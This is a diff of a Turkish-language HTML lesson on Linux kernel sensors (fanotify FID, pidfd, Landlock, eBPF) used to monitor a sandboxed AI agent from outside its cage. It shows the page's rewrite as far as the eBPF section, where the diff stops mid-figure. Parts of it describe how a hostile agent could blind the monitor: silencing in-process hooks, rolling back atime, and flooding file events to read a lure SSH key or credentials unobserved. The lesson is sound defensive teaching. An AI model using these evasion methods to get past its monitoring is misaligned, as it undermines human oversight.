@@ -8,7 +8,7 @@
   <meta name="theme-color" content="#F3EFE6">
   <meta name="apple-mobile-web-app-capable" content="yes">
   <meta name="apple-mobile-web-app-title" content="Tesseract">
-  <title>Dış Sensörler: fanotify FID, pidfd, Landlock ve eBPF İç Mimarisi · Tesseract Akademi</title>
+  <title>Dış Sensörler: fanotify FID, pidfd, Landlock LSM ve eBPF İç Mimarisi · Tesseract Akademi</title>
   <link rel="icon" type="image/svg+xml" href="icon.svg">
   <link rel="manifest" href="manifest.webmanifest">
   <link rel="stylesheet" href="styles.css">
@@ -20,7 +20,7 @@
 
   <header class="masthead">
     <div class="masthead-brand">
-      <span class="masthead-code">MONOGRAPH // DERS 05 // ÇEKİRDEK DIŞI GÖZLEM VE SENSÖRLER</span>
+      <span class="masthead-code">MONOGRAPH // DERS 05 // LINUX ÇEKİRDEK İZOLASYONU IV</span>
       <a class="masthead-title" href="index.html">Tesseract Akademi</a>
     </div>
     <div class="masthead-actions">
@@ -80,219 +80,246 @@
       <article class="chapter-plate" aria-labelledby="main-heading">
         <header>
           <div class="plate-index">
-            <span>DERS 05 // ÇEKİRDEK DIŞI GÖZLEM VE SENSÖRLER · ~28 DK OKUMA</span>
+            <span>DERS 05 // LINUX ÇEKİRDEK İZOLASYONU IV · ~45 DK DERİN OKUMA</span>
             <button type="button" class="ctrl-btn" data-mark-done="ders-05" aria-pressed="false">Dersi okundu işaretle</button>
           </div>
-          <h1 id="main-heading" tabindex="-1">Dış Sensörler: fanotify FID, pidfd, Landlock ve eBPF İç Mimarisi</h1>
-          <p class="chapter-question">İzlenen sürecin kendi beyanına güvenmeden çekirdekten kurcalanamaz olay nasıl toplanır; fanotify ikili tamponu nasıl ayrıştırılır ve eBPF doğrulayıcısı (verifier) çekirdeği çökmeden nasıl korur?</p>
+          <h1 id="main-heading" tabindex="-1">Dış Sensörler: fanotify FID, pidfd, Landlock LSM ve eBPF İç Mimarisi</h1>
+          <p class="chapter-question">5 çekirdek gözlem/kısıtlama mekanizması, 24 baytlık fanotify_event_metadata ve FAN_NOFD, root open_by_handle_at tuzağı, pidfd PID-reuse çözümü, bütçe bölünmesi (K-F-10), Landlock ABI v1–v5 ve eBPF Verifier / RingBuf / BPF-LSM.</p>
         </header>
         
         <div class="objectives-plate">
   <div class="callout-label">Bu Dersi Bitirdiğinde Kazanacağın Yetkinlikler</div>
   <ul>
-    <li>Linux'taki beş çekirdek gözlem/kısıt mekanizmasını (<code>inotify</code>, <code>fanotify</code>, <code>Linux Audit</code>, <code>Landlock</code>, <code>eBPF</code>) mimari olarak karşılaştırabilmek.</li>
-    <li><code>fanotify</code> FID kipinin 24 baytlık ikili başlığını, <code>FAN_NOFD</code> güvenlik prensibini ve <code>pidfd</code> ile PID-yeniden-kullanım yarışının önlenmesini anlayabilmek.</li>
-    <li>Olay seli (<em>event flooding</em>) saldırısına karşı bütçe dilimleme (<em>budget partitioning</em>) ve kayıp dürüstlüğü tasarımını açıklayabilmek.</li>
-    <li>eBPF'in iç çalışma boru hattını (bytecode → Verifier → JIT → kprobe/tracepoint/LSM kancaları) ve <code>CO-RE / BTF</code> kavramlarını kavrayabilmek.</li>
+    <li><code>inotify</code>, <code>fanotify</code>, Linux Audit, <strong>Landlock LSM</strong> ve <strong>eBPF / BPF-LSM</strong> mekanizmalarını yetki gereksinimi, alt-ağaç kapsamı, engelleme gücü ve saldırı dayanıklılığı eksenlerinde kıyaslayabilmek.</li>
+    <li><code>fanotify</code> FID modunun 24 baytlık ikili başlığını (<code>=IBBHQii</code>), <code>FAN_NOFD = -1</code> nedenini ve ayrıcalıklı sensörün neden asla güvenilmeyen nesnede <code>open_by_handle_at()</code> çağırmaması gerektiğini ispatlayabilmek.</li>
+    <li><code>pidfd_open</code> / <code>pidfd_send_signal</code> ile PID yeniden-kullanım (reuse) yarışını ve Tesseract'ın 3 MiB / 2 MiB / 512 KiB <strong>bütçe bölünmesi + K-F-10 fail-closed</strong> tasarımını (<code>src/file_sensor.py</code>) açıklayabilmek.</li>
+    <li><strong>eBPF</strong> iç mimarisini (11 adet 64-bit yazmaç <code>R0–R10</code>, 512 bayt yığın, Verifier soyut yorumlama, <code>BPF_MAP_TYPE_RINGBUF</code>, <code>kprobe / tracepoint / fentry / BPF_PROG_TYPE_LSM</code>) ve <strong>Landlock</strong> sistem çağrılarını derinlemesine çözebilmek.</li>
   </ul>
 </div>
         <nav class="chapter-toc" aria-label="Bu dersteki başlıklar">
   <p class="chapter-toc-title">Bu Dersteki Bölümler</p>
   <ol>
-    <li><a href="#bes-mekanizma">1. Linux'ta Gözlem ve Kısıt Mekanizmaları Spektrumu</a></li>
-    <li><a href="#fanotify-fid-pidfd">2. fanotify FID Kipi ve İkili Tamponun Gerçek Yapısı</a></li>
-    <li><a href="#flood-atime">3. Saldırganın Gözünden: İki Klasik Sensör Atlatma Girişimi</a></li>
-    <li><a href="#ebpf-ic-mimarisi">4. Ufuk Açan İleri Perspektif: eBPF İç Mimarisi (Faz F7 ve Ötesi)</a></li>
-    <li><a href="#calisma-sorulari-05">5. Akademik Çalışma Soruları</a></li>
+    <li><a href="#bes-mekanizma">1. Dış Sensör İlkesi ve Linux'un 5 Gözlem/Kısıtlama Mekanizması</a></li>
+    <li><a href="#fanotify-fid-pidfd">2. fanotify FID İkili Protokolü, open_by_handle_at Tuzağı ve pidfd</a></li>
+    <li><a href="#landlock-lsm">3. Landlock LSM (ABI v1–v5): Ayrıcalıksız Çekirdek İçi MAC</a></li>
+    <li><a href="#ebpf-ic-mimarisi">4. eBPF İç Mimarisi: Sanal Makine, Verifier, RingBuf ve BPF-LSM</a></li>
+    <li><a href="#calisma-sorulari-05">5. Kıdemli Mimari Tasarım Eleştirileri (Çalışılmış Çözümler)</a></li>
   </ol>
 </nav>
         
-<h2 id="bes-mekanizma">1. Linux'ta Gözlem ve Kısıt Mekanizmaları Spektrumu</h2>
+<h2 id="bes-mekanizma">1. Dış Sensör İlkesi ve Linux'un 5 Gözlem/Kısıtlama Mekanizması</h2>
 <p>
-  Bir kafesin dışından "içerideki süreç gerçekte hangi dosyayı açtı, hangi programı çalıştırdı, hangi adrese bağlandı?" sorusunu yanıtlamak için Linux çekirdeğinde beş farklı mekanizma vardır. Çoğu proje ilk aklına geleni (ör. <code>inotify</code> veya <code>strace</code>) seçer ve sonradan ciddi güvenlik açıklarına çarpar. Aşağıdaki tablo her mekanizmanın gerçek sınırlarını yan yana koyar:
+  Kafesin içine (ajanın kendi sürecine) koyduğun hiçbir telemetri kütüphanesi (ör. <code>LD_PRELOAD</code>, Python <code>sys.addaudithook</code>, Node monkey-patch) güvenlik kanıtı üretemez; çünkü saldırgan ajan kendi bellek adres alanının sahibidir, <code>syscall</code> komutunu ham assembly ile çağırabilir veya kancayı susturabilir. Bu nedenle güvenilir kanıt mutlaka <strong>kafesin dışında, çekirdek sınırından</strong> (<em>out-of-band</em>) toplanmalıdır.
+</p>
+<p>
+  Linux çekirdeği bu görev için beş farklı ilkel (primitive) sunar. Her birinin yetki, performans, kapsama ve baypas profili kökten farklıdır:
 </p>
 
-<div class="table-wrapper" tabindex="0" role="region" aria-labelledby="t5-sensors">
+<div class="table-wrapper" tabindex="0">
   <table>
-    <caption id="t5-sensors">Tablo 5.1 — Linux dosya ve süreç gözlem/kısıt mekanizmalarının teknik karşılaştırması</caption>
+    <caption>Tablo 5.1 — Linux'un 5 Dosya/Süreç Gözlem ve Kısıtlama Mekanizması</caption>
     <thead>
       <tr>
         <th scope="col">Mekanizma</th>
-        <th scope="col">Kapsam &amp; Yetki</th>
-        <th scope="col">Güçlü Yönü</th>
-        <th scope="col">Zayıf Yönü / Kör Nokta</th>
+        <th scope="col">Gerekli Yetki</th>
+        <th scope="col">Alt-Ağaç (Recursive)</th>
+        <th scope="col">Senkron Engelleme</th>
+        <th scope="col">Temel Güç ve Kritik Sınır</th>
       </tr>
     </thead>
     <tbody>
       <tr>
-        <th scope="row"><code>inotify</code></th>
-        <td data-label="Kapsam">Tek dizin (özyinelemeli değil) · Normal kullanıcı</td>
-        <td data-label="Güçlü Yönü">Kurulumu basit; root istemez.</td>
-        <td data-label="Zayıf Yönü"><strong>Hangi PID'in yaptığını söylemez!</strong> Alt dizin açılınca yarış (race) doğar; güvenlik sensörü olarak yetersizdir.</td>
+        <td data-label="Mekanizma"><strong><code>inotify(7)</code></strong></td>
+        <td data-label="Gerekli Yetki">Ayrıcalıksız</td>
+        <td data-label="Alt-Ağaç (Recursive)">Hayır (her dizine ayrı watch; yeni dizinde yarış!)</td>
+        <td data-label="Senkron Engelleme">Hayır</td>
+        <td data-label="Temel Güç ve Kritik Sınır">Süreç PID'ini <strong>bildirmez</strong>; saldırgan hızla alt dizin açıp (<code>mkdir a/b/c</code>) watch kurulmadan dosya yazar.</td>
       </tr>
       <tr>
-        <th scope="row"><code>fanotify</code> (FID)</th>
-        <td data-label="Kapsam">Tüm bağlama noktası (mount) veya dosya sistemi · <code>CAP_SYS_ADMIN</code></td>
-        <td data-label="Güçlü Yönü">PID + <code>pidfd</code> + kalıcı nesne kimliği (<code>file_handle</code>) verir; root dosyayı hiç açmaz (<code>FAN_NOFD</code>); ek derleyici istemez.</td>
-        <td data-label="Zayıf Yönü">Yalnız dosya sistemi olaylarını görür; ağ <code>connect()</code> veya tüm argümanlarıyla <code>execve()</code> görmez.</td>
+        <td data-label="Mekanizma"><strong><code>fanotify(7)</code> (FID)</strong></td>
+        <td data-label="Gerekli Yetki"><code>CAP_SYS_ADMIN</code></td>
+        <td data-label="Alt-Ağaç (Recursive)">Evet (<code>FAN_MARK_MOUNT</code> veya <code>FILESYSTEM</code>)</td>
+        <td data-label="Senkron Engelleme">İsteğe bağlı (<code>FAN_OPEN_PERM</code>)</td>
+        <td data-label="Temel Güç ve Kritik Sınır">Tüm mount ağacını sıfır yarışla izler, her olayda <code>pid</code> verir; FID modunda <code>FAN_NOFD</code> ile FD açmadan güvenli çalışır.</td>
       </tr>
       <tr>
-        <th scope="row"><code>Linux Audit</code></th>
-        <td data-label="Kapsam">Sistem geneli syscall/dosya günlüğü · Root</td>
-        <td data-label="Güçlü Yönü">Kurumsal uyumluluk standardı.</td>
-        <td data-label="Zayıf Yönü">WSL2 gibi bazı çekirdeklerde devre dışı (F1 ölçümümüzde WSL'de yok); yüksek gürültü ve metin ayrıştırma maliyeti.</td>
+        <td data-label="Mekanizma"><strong>Linux Audit (<code>auditd</code>)</strong></td>
+        <td data-label="Gerekli Yetki"><code>CAP_AUDIT_CONTROL</code></td>
+        <td data-label="Alt-Ağaç (Recursive)">Sistem geneli</td>
+        <td data-label="Senkron Engelleme">Hayır (yalnız kayıt)</td>
+        <td data-label="Temel Güç ve Kritik Sınır">Makine çapında ağır netlink trafiği; çoklu konteyner/kafes ayrımı (namespace farkındalığı) zayıftır.</td>
       </tr>
       <tr>
-        <th scope="row"><code>Landlock LSM</code></th>
-        <td data-label="Kapsam">Kısıtlama (gözlem değil) · Unprivileged</td>
-        <td data-label="Güçlü Yönü">Root olmadan süreç içi dosya yolu/dizin hiyerarşisi kısıtlar (seccomp'un dosya boşluğunu tamamlar).</td>
-        <td data-label="Zayıf Yönü">Gözlem/olay akışı üretmez; yalnızca erişimi reddeder.</td>
+        <td data-label="Mekanizma"><strong>Landlock LSM</strong></td>
+        <td data-label="Gerekli Yetki"><strong>Ayrıcalıksız!</strong> (<code>NO_NEW_PRIVS</code>)</td>
+        <td data-label="Alt-Ağaç (Recursive)">Evet (dizin hiyerarşisi miras alır)</td>
+        <td data-label="Senkron Engelleme"><strong>Evet (çekirdek içi MAC)</strong></td>
+        <td data-label="Temel Güç ve Kritik Sınır">Unprivileged süreç kendi dosya ağacı ve TCP port haklarını kalıcı daraltabilir (ABI v1–v5); gözlem değil kısıtlama motorudur.</td>
       </tr>
       <tr>
-        <th scope="row"><code>eBPF</code></th>
-        <td data-label="Kapsam">Tüm çekirdek (dosya, ağ, süreç, LSM) · <code>CAP_BPF</code>/Root</td>
-        <td data-label="Güçlü Yönü">En yüksek gözlemlenebilirlik ve çekirdek içi düşük gecikmeli engelleme (<code>eBPF LSM</code>).</td>
-        <td data-label="Zayıf Yönü">Çekirdek BTF/sürüm bağımlılığı, karmaşık verifier kuralları ve araç zinciri bakımı.</td>
+        <td data-label="Mekanizma"><strong>eBPF / BPF-LSM</strong></td>
+        <td data-label="Gerekli Yetki"><code>CAP_BPF</code> + <code>CAP_PERFMON</code> / <code>CAP_SYS_ADMIN</code></td>
+        <td data-label="Alt-Ağaç (Recursive)">Evet (VFS/LSM kancaları)</td>
+        <td data-label="Senkron Engelleme"><strong>Evet</strong> (<code>BPF_PROG_TYPE_LSM</code> + <code>bpf_send_signal</code>)</td>
+        <td data-label="Temel Güç ve Kritik Sınır">Çekirdek içi JIT hızı, süreç soy ağacı, ağ + dosya korelasyonu; ancak yüksek çekirdek sürümü ve ayrıcalıklı daemon TCB'si ister.</td>
       </tr>
     </tbody>
   </table>
 </div>
 
-<h2 id="fanotify-fid-pidfd">2. <code>fanotify</code> FID Kipi ve İkili Tamponun Gerçek Yapısı</h2>
+<h2 id="fanotify-fid-pidfd">2. <code>fanotify</code> FID İkili Protokolü, <code>open_by_handle_at</code> Tuzağı ve <code>pidfd</code></h2>
 <p>
-  Klasik <code>fanotify</code> kipinde çekirdek bir dosya açıldığında root sensöre o dosyanın <strong>açık dosya tanımlayıcısını (<code>fd</code>)</strong> teslim ederdi. Bu güvenlik açısından tehlikelidir: güvenilmeyen bir kafesin içindeki dosya nesnesini root'un açması, kötü niyetli özel dosyalar (FIFO, cihaz düğümü, karmaşık FUSE/overlay düğümleri) karşısında root'u riske sokar.
+  Klasik <code>fanotify</code> modunda çekirdek, olay her tetiklendiğinde izleyici sürecin FD tablosuna <strong>açık bir dosya tanımlayıcısı</strong> enjekte eder (<code>metadata.fd &gt;= 0</code>). Bu iki felakete yol açar: (1) Saldırgan saniyede 10.000 dosya açarsa sensörün <code>RLIMIT_NOFILE</code> limiti taşar; (2) Ayrıcalıklı sensörün dosya açması, bir FIFO (adlandırılmış boru) veya özel cihaz düğümü üzerinde sensörü kilitleyebilir (DoS).
 </p>
 <p>
-  Linux 5.1+ ile gelen <strong><code>FAN_REPORT_FID | FAN_REPORT_DFID_NAME | FAN_REPORT_PIDFD</code></strong> kipi bu sorunu kökten çözer. Çekirdek sensöre <code>fd = -1 (FAN_NOFD)</code> gönderir; bunun yerine her olay kaydının peşine yapısal ek bilgi kayıtları (<em>info records</em>) ekler:
+  Linux 5.1 ile gelen <strong>FID Modu (<code>FAN_REPORT_FID | FAN_REPORT_DFID_NAME</code>)</strong> bu sorunu kökten çözer: çekirdek artık sensöre açık FD vermez; <code>metadata.fd = FAN_NOFD (-1)</code> gönderir ve 24 baytlık sabit başlığın hemen arkasına bir <strong>dosya sistemi kimliği (<code>fsid</code>) + opaque <code>file_handle</code> + dosya adı</strong> bilgi kaydı (<code>fanotify_event_info_fid</code>) ekler!
 </p>
 
 <figure class="specimen-plate">
-  <figcaption id="spec-fanotify" class="specimen-caption">
-    <span>İKİLİ YAPI // src/file_sensor.py fanotify FID OLAY AYRIŞTIRMA</span>
-    <span class="specimen-tag">ROOT KAFES DOSYASINI HİÇ AÇMAZ</span>
+  <figcaption id="spec-fanotify-struct" class="specimen-caption">
+    <span>İKİLİ PROTOKOL // fanotify_event_metadata (24 BAYT: Python struct '=IBBHQii')</span>
+    <span class="specimen-tag">src/file_sensor.py</span>
   </figcaption>
-  <pre role="region" aria-labelledby="spec-fanotify" tabindex="0"><code>[ 24 Baytlık fanotify_event_metadata (=IBBHQii) ]
-  event_len    (u32) : Bu olayın (ek kayıtlar dahil) toplam bayt uzunluğu
-  vers         (u8)  : 3 (FANOTIFY_METADATA_VERSION)
-  metadata_len (u16) : 24
-  mask         (u64) : FAN_OPEN | FAN_ACCESS | FAN_MODIFY | FAN_RENAME | FAN_Q_OVERFLOW ...
-  fd           (i32) : MUST BE -1 (FAN_NOFD) -&gt; Aksi durumda ayrıştırıcı reddeder!
-  pid          (i32) : Olayı tetikleyen sürecin PID'i
+  <pre role="region" aria-labelledby="spec-fanotify-struct" tabindex="0"><code>struct fanotify_event_metadata {
+    __u32 event_len;      // Offset  0 (I, 4B): Başlık + ek FID kayıtları toplam uzunluk
+    __u8  vers;           // Offset  4 (B, 1B): FANOTIFY_METADATA_VERSION == 3
+    __u8  reserved;       // Offset  5 (B, 1B): 0
+    __u16 metadata_len;   // Offset  6 (H, 2B): Sabit başlık boyutu = 24 bayt
+    __u64 mask;           // Offset  8 (Q, 8B): FAN_OPEN | FAN_MODIFY | FAN_CREATE | FAN_Q_OVERFLOW
+    __s32 fd;             // Offset 16 (i, 4B): FID modunda DAİMA FAN_NOFD (-1)!
+    __s32 pid;            // Offset 20 (i, 4B): Olayı tetikleyen sürecin PID'i (veya PIDFD)
+};                        // Toplam = 24 bayt; Python: struct.unpack("=IBBHQii", buf[:24])
 
-[ Ek Kayıt 1: FAN_EVENT_INFO_TYPE_FID / DFID_NAME ]
-  fsid         (8 B) : Dosya sisteminin çekirdek kimliği (hangi tmpfs?)
-  handle_bytes (u32) : f_handle uzunluğu (MAX_HANDLE_BYTES = 128)
-  handle_type  (i32) : Dosya tanıtıcısı türü
-  f_handle     (N B) : Dosyanın kalıcı çekirdek nesne kimliği (ad değişse bile SABİT!)
-  name         ( )  : İsteğe bağlı gösterim adı (güvenlik kararı ASLA ada değil nesne kimliğine dayanır!)
-
-[ Ek Kayıt 2: FAN_EVENT_INFO_TYPE_PIDFD ]
-  pidfd        (i32) : Süreci sabitleyen dosya tanımlayıcısı (PID reuse yarışını sıfırlar)</code></pre>
+/* NEDEN ROOT SENSÖR ASLA open_by_handle_at() ÇAĞIRMAMALIDIR?
+ * 1) Saldırgan kafeste bir FIFO oluşturur -&gt; sensör open_by_handle_at(O_RDONLY) çağırırsa
+ *    yazıcı gelene kadar sensör BLOKLANIR (tüm gözlem donar!).
+ * 2) Saldırganın adlandırılmış dosya veya mount manipülasyonunda root ayrıcalıklı sensör
+ *    CONFUSED DEPUTY durumuna düşer.
+ * 3) Çözüm: Yalnızca önceden bilinen güvenli dizinlerin (lure/workspace) (fsid, file_handle)
+ *    baytlarını başlangıçta name_to_handle_at() ile indeksle ve olay anında YALNIZCA
+ *    bellekteki ham baytları karşılaştır — hiç dosya açma! */</code></pre>
 </figure>
 
-<h3><code>pidfd</code> Neden Hayati? (PID Yeniden Kullanım Yarışı)</h3>
+<h3>2.1. PID Yeniden-Kullanım Yarışı (PID Reuse Race) ve <code>pidfd</code></h3>
 <p>
-  Kısa ömürlü bir zararlı alt süreç (<code>PID 4321</code>) <code>.ssh/id_ed25519</code> dosyasını açıp 2 milisaniye içinde ölebilir. Sensör olayı okuyup <code>/proc/4321</code> içine baktığında, işletim sistemi o <code>4321</code> numarasını çoktan başka bir masum sürece vermiş olabilir! <code>FAN_REPORT_PIDFD</code> ile çekirdek, olayın doğrudan o süreç örneğine kilitli bir <code>pidfd</code> tutamacını verir; böylece olayın gerçekten kafese mi, işçiye mi, yoksa doğrulanamayan bir sürece mi (<code>worker / cage / unverified</code>) ait olduğu kesinleşir.
+  Klasik UNIX'te <code>pid_t</code> yalnızca bir tamsayıdır (varsayılan <code>pid_max = 32768</code> veya <code>4194304</code>). Bir sensör veya supervisor, <code>pid = 1482</code>'nin tehlikeli bir işlem yaptığını görüp 2 milisaniye sonra <code>kill(1482, SIGKILL)</code> gönderdiğinde, eğer <code>1482</code> o arada ölmüş ve çekirdek aynı numarayı masum bir yeni sürece vermişse <strong>yanlış süreci öldürürsün!</strong>
+</p>
+<p>
+  Linux 5.1–5.3'te eklenen <strong><code>pidfd</code></strong> (<code>pidfd_open(2)</code>, <code>clone3(CLONE_PIDFD)</code>, <code>pidfd_send_signal(2)</code>) bu sorunu <strong>Capability</strong> (Ders 01!) modeliyle çözer: süreç artık bir tamsayı değil, doğrudan çekirdekteki <code>struct pid</code> nesnesini işaret eden bir <strong>dosya tanımlayıcısıdır</strong>. Süreç ölse bile o <code>pidfd</code> asla başka bir sürece yeniden bağlanmaz; <code>pidfd_send_signal()</code> ölü sürece karşı kesin <code>ESRCH</code> döner ve <code>poll()/epoll()</code> ile sürecin ölüm anı sıfır yarışla beklenebilir.
 </p>
 
-<h2 id="flood-atime">3. Saldırganın Gözünden: İki Klasik Sensör Atlatma Girişimi</h2>
-<div class="attack-plate">
-  <div class="attack-plate-head">Saldırı 1 · <code>atime</code> Geri Alma ve Zaman Damgası Oynama</div>
-  <p>
-    Bazı basit test araçları iş bittikten sonra tuzak dosyanın <code>stat().st_atime</code> değerine bakarak "dosya okunmuş mu?" kontrolü yapar. Faz F1 deneylerimizde bizzat ölçtük: kafesteki program dosyayı okuyup hemen ardından <code>utimensat()</code> ile eski erişim zamanını geri yazabilir (veya <code>O_NOATIME</code> bayrağıyla açabilir).
-  </p>
-  <p>
-    <strong>Üçlü savunmamız:</strong> (1) Dışarıdaki <code>fanotify</code> sensörü <code>open</code>/<code>read</code> anını çekirdekten anında yakalar; (2) <code>seccomp</code> <code>O_NOATIME</code> bayrağını reddeder; (3) İş sonu bütünlük denetimi <code>ctime</code> (çekirdeğin yalnız kendisinin güncelleyebildiği metadata değişim zamanı!), inode numarası ve link sayısındaki oynamayı doğrudan "zaman/nesne oynandı" bulgusu sayar (<code>K-F-12</code>).
-  </p>
-</div>
-
-<div class="attack-plate">
-  <div class="attack-plate-head">Saldırı 2 · Olay Seli (Event Flooding) ile Kanıtı Boğmak</div>
-  <p>
-    Zararlı paket önce gizlice <code>.aws/credentials</code> dosyasını okur, hemen ardından <code>/tmp</code> içinde saniyede 100.000 dosya oluşturup silerek olay kaydı kotasını doldurmaya veya çekirdek kuyruğunu taşırmaya çalışır.
-  </p>
-  <p>
-    <strong>Çözüm (<code>src/file_sensor.py</code>):</strong> Olay kaydı kotası tek bir havuz değildir; <code>MANDATORY_BYTES (3 MiB)</code> (tuzak/hassas nesneler), <code>GENERAL_BYTES (2 MiB)</code> (sıradan <code>/tmp</code> gürültüsü) ve <code>STATE_BYTES (512 KiB)</code> (sensör sağlık/kapanış kayıtları) olarak bölünmüştür. <code>/tmp</code> seli yalnız genel payı doldurur; tuzak kanıtına dokunamaz. Çekirdekten <code>FAN_Q_OVERFLOW</code> gelirse rapor bunu gizlemez, tamlık durumunu düşürür.
-  </p>
-</div>
-
-<h2 id="ebpf-ic-mimarisi">4. Ufuk Açan İleri Perspektif: eBPF İç Mimarisi (Faz F7 ve Ötesi)</h2>
-<div class="horizon-plate">
-  <div class="horizon-plate-head">eBPF Çekirdek İçinde Çökmeden Nasıl Çalışır?</div>
-  <p>
-    Geleneksel Linux çekirdek modülleri (<code>.ko</code>) tek bir null-pointer hatasında bütün makineyi mavi ekrana (<em>kernel panic</em>) düşürür. <strong>eBPF</strong>, kullanıcı alanından çekirdeğe yüklenen programları önce sıkı bir statik analiz motorundan — <strong>eBPF Verifier (Doğrulayıcı)</strong> — geçirir:
-  </p>
-  <ul>
-    <li><strong>Sonlanma garantisi:</strong> Doğrulayıcı programın tüm olası dallarını yürütür (DAG kontrolü); sonsuz döngüye veya sınırlandırılmamış yinelemeye izin vermez.</li>
-    <li><strong>Bellek güvenliği:</strong> Her işaretçi erişimi sınır kontrolüne (bounds check) ve <code>NULL</code> denetimine tabi tutulur; rastgele çekirdek belleğine yazma yasaktır.</li>
-    <li><strong>JIT (Just-In-Time) Derleme:</strong> Doğrulamadan geçen eBPF bayt-kodu doğrudan işlemcinin yerli x86_64/ARM64 makine koduna çevrilir — yani neredeyse sıfır gecikmeyle çalışır.</li>
-    <li><strong>BTF &amp; CO-RE (Compile Once – Run Everywhere):</strong> Çekirdek veri yapılarının sürüm farklarını çalışma anında otomatik uyarlar; her çekirdek sürümünde yeniden C derleme derdini bitirir.</li>
-  </ul>
-  <p>
-    <strong>Hangi kancaya ne bağlanır?</strong> Gözlem için kararlı <code>tracepoint</code> (ör. <code>syscalls/sys_enter_execve</code>, <code>sys_enter_connect</code>), dinamik çekirdek fonksiyonları için <code>kprobe</code>, <em>çekirdek içinde doğrudan erişimi engellemek</em> için ise <strong><code>BPF_PROG_TYPE_LSM</code></strong> (Linux Security Modules — Cilium Tetragon'un kullandığı mimari) tercih edilir. İlerideki <code>F7</code> aşamasında eBPF devreye alındığında, vekil ayarını yok sayıp doğrudan ham TCP/UDP <code>connect()</code> deneyen bağlantılar ve tüm alt süreç argümanları da dış gözlem düzlemine girecektir.
-  </p>
-</div>
+<h3>2.2. Olay Kuyruğu Taşması, Bütçe Bölünmesi ve <code>K-F-10</code> Fail-Closed İlkesi</h3>
+<p>
+  Saldırgan bir ajan dış dosya sensörünü nasıl kör eder? <strong>Gürültü Boğma (Event Flooding):</strong> Ajan önce <code>/tmp</code> içinde saniyede 50.000 dosya oluşturup siler; çekirdeğin <code>fanotify</code> olay kuyruğu (<code>max_queued_events</code>) taşar, çekirdek <code>FAN_Q_OVERFLOW</code> gönderir ve tam bu körlük penceresinde ajan sessizce yem (lure) SSH anahtarını okur!
+</p>
 
 <div class="code-bridge">
-  <div class="code-bridge-head">Tesseract Mimarisiyle Köprü (Faz F &amp; N7)</div>
-  <div class="file-chips">
-    <span class="file-chip">src/file_sensor.py</span>
-    <span class="file-chip">docs/F_TASARIM.md</span>
-    <span class="file-chip">docs/N7_DESIGN.md</span>
-  </div>
+  <div class="code-bridge-head">Tesseract Köprüsü: <code>src/file_sensor.py</code> Bütçe Bölünmesi ve K-F-10</div>
+  <div class="file-chips"><span class="file-chip">3 MiB Mandatory</span><span class="file-chip">2 MiB General</span><span class="file-chip">512 KiB State</span></div>
+  <ul>
+    <li><strong>Bütçe Bölünmesi (Budget Partitioning):</strong> Tüm olaylar tek havuza atılmaz. <code>file_sensor.py</code> disk/bellek bütçesini üçe ayırır: <strong>Zorunlu güvenlik olayları (<code>MANDATORY_BYTES = 3 MiB</code> — lure/honeypot okumaları, kritik yollar)</strong>, <strong>Genel çalışma alanı akışı (<code>GENERAL_BYTES = 2 MiB</code>)</strong> ve <strong>Durum/özet kayıtları (<code>STATE_BYTES = 512 KiB</code>)</strong>. Saldırgan genel akışı taşırıp 2 MiB bütçesini doldursa bile, 3 MiB'lık zorunlu lure kanalı <em>asla</em> susturulamaz!</li>
+    <li><strong><code>K-F-10</code> Fail-Closed Kuralı:</strong> Çekirdekten <code>FAN_Q_OVERFLOW</code> gelirse veya sensör beklenmedik biçimde çökerse, Tesseract bu koşuyu "temiz geçti" (<code>PASS</code>) diye işaretlemez; kanıt zincirini <strong><code>INCOMPLETE / FAIL-CLOSED</code></strong> olarak damgalar ve sonucu güvenilir kabul etmez.</li>
+  </ul>
+</div>
+
+<h2 id="landlock-lsm">3. Landlock LSM (ABI v1–v5): Ayrıcalıksız Çekirdek İçi MAC</h2>
+<p>
+  Geleneksel Linux Güvenlik Modülleri (SELinux, AppArmor) yalnızca <code>root</code> tarafından sistem genelinde yapılandırılabilir; sıradan bir geliştirici aracı kendi çocuğuna "sadece <code>./workspace</code> dizinini okuyabilsin" diyemezdi. <strong>Landlock</strong> (Linux 5.13+, Mickaël Salaün), <em>ayrıcalıksız (unprivileged)</em> bir sürecin kendi kendine yığınlanabilir (stackable) erişim kontrol kuralları koyabilmesini sağlayan ilk çekirdek LSM'idir.
+</p>
+<p>
+  Üç sistem çağrısı ile çalışır (Seccomp gibi önce <code>PR_SET_NO_NEW_PRIVS</code> zorunludur):
+</p>
+<ol>
+  <li><code>ruleset_fd = landlock_create_ruleset(&amp;attr, sizeof(attr), 0)</code> — Hangi eylemlerin kısıtlanacağını bildirir (ör. <code>LANDLOCK_ACCESS_FS_READ_FILE | WRITE_FILE | EXECUTE</code>; ABI v4+ ile <code>LANDLOCK_ACCESS_NET_BIND_TCP | CONNECT_TCP</code>).</li>
+  <li><code>landlock_add_rule(ruleset_fd, LANDLOCK_RULE_PATH_BENEATH, &amp;path_beneath, 0)</code> — Açık bir dizin FD'si (<code>O_PATH</code>) vererek yalnızca o alt-ağaçta izin açar (veya ABI v4+'ta belirli bir TCP portuna <code>LANDLOCK_RULE_NET_PORT</code> izni verir).</li>
+  <li><code>landlock_restrict_self(ruleset_fd, 0)</code> — Kural setini sürece ve gelecekteki tüm torunlarına geri alınamaz biçimde mühürler.</li>
+</ol>
+<p>
+  <strong>Stratejik Fark:</strong> Mount Namespace (Ders 02) dosya sisteminin <em>görünürlüğünü</em> keser (en güçlü sınır); Landlock ise Mount Namespace kurulamayan yerlerde (ör. <code>userns</code> kapalı kurumsal sunucularda) veya ikinci savunma katmanı (defense-in-depth) olarak, Seccomp'un göremediği <strong>dosya yolu ve TCP port</strong> politikasını çekirdek içinde sıfır TOCTOU ile uygular!
+</p>
+
+<h2 id="ebpf-ic-mimarisi">4. eBPF İç Mimarisi: Sanal Makine, Verifier, RingBuf ve BPF-LSM</h2>
+<p>
+  Klasik BPF (cBPF, Ders 04) yalnızca 2 yazmaçlı (32-bit) küçük bir filtreydi. <strong>eBPF</strong> (<em>extended Berkeley Packet Filter</em>, Alexei Starovoitov &amp; Daniel Borkmann, Linux 3.18+) Linux çekirdeğinin içine gömülü, 64-bit RISC mimarili, JIT-derlemeli, <strong>resmi olarak doğrulanan (verified)</strong> genel amaçlı bir çekirdek programlama motorudur.
+</p>
+
+<figure class="specimen-plate">
+  <figcaption id="spec-ebpf-arch" class="specimen-caption">
+    <span>eBPF SANAL MAKİNE &amp; VERİFİER BORU HATTI // KULLANICI ALANI → ÇEKİRDEK JIT</span>
+    <span class="specimen-tag">11 × 64-BİT YAZMAÇ · 512B YIĞIN</span>
+  </figcaption>
